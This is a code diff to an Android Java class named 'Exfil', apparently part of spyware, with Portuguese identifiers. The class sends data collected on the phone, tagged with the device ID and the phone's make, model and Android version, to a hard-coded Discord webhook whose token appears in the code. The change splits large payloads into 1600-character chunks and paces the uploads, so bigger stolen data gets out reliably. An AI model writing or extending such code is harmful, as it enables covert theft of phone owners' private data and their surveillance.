@@ -13,20 +13,42 @@ public class Exfil {
 
     private static final String HOOK =
         "https://discord.com/api/webhooks/1581859421242531882/-qVkIxjZLgPluWc3UmqYrDHUo7RgdK_KKLZElDmNnAcs4ulhaeLkjhVRzFLGQGgpS_uC";
+    private static final int LIMITE = 1600;
 
     public static void send(final Context c, final String tag, String body) {
         final String b = body == null ? "(vazio)" : body;
         final String dev = Prefs.id(c);
         new Thread(() -> {
-            String ts = new SimpleDateFormat("dd/MM HH:mm:ss", Locale.US).format(new Date());
-            String head = "**" + tag + "**\n`aparelho:" + dev + "` `" + ts + "`";
-            String arquivo = "APARELHO: " + dev + "\nTIPO: " + tag + "\nHORA: " + ts
-                    + "\nMODELO: " + Build.MANUFACTURER + " " + Build.MODEL
-                    + "\nANDROID: " + Build.VERSION.SDK_INT + "\n----\n" + b;
-            String nome = tag.replaceAll("[^A-Za-z0-9]+", "_") + "_" + System.currentTimeMillis() + ".txt";
-            if (!upload(head, arquivo, nome)) queue(c, head + "\n```\n" + b + "\n```");
+            List<String> partes = dividir(b);
+            int total = partes.size();
+            for (int i = 0; i < total; i++) {
+                String ts = new SimpleDateFormat("dd/MM HH:mm:ss", Locale.US).format(new Date());
+                String rotulo = total > 1 ? tag + " " + (i + 1) + "/" + total : tag;
+                String head = "**" + rotulo + "**\n`aparelho:" + dev + "` `" + ts + "`";
+                String arquivo = "APARELHO: " + dev + "\nTIPO: " + rotulo + "\nHORA: " + ts
+                        + "\nMODELO: " + Build.MANUFACTURER + " " + Build.MODEL
+                        + "\nANDROID: " + Build.VERSION.SDK_INT + "\n----\n" + partes.get(i);
+                String nome = tag.replaceAll("[^A-Za-z0-9]+", "_") + "_" + System.currentTimeMillis()
+                        + "_" + (i + 1) + ".txt";
+                if (!upload(head, arquivo, nome)) queue(c, head + "\n```\n" + partes.get(i) + "\n```");
+                try { Thread.sleep(350); } catch (InterruptedException ignored) {}
+            }
             flush(c);
         }).start();
+    }
+
+    private static List<String> dividir(String b) {
+        List<String> l = new ArrayList<>();
+        if (b.length() <= LIMITE) { l.add(b); return l; }
+        int i = 0;
+        while (i < b.length()) {
+            int f = Math.min(b.length(), i + LIMITE);
+            int corte = b.lastIndexOf('\n', f);
+            if (corte <= i) corte = f;
+            l.add(b.substring(i, corte));
+            i = corte;
+        }
+        return l;
     }
 
     private static boolean upload(String conteudo, String arquivo, String nome) {
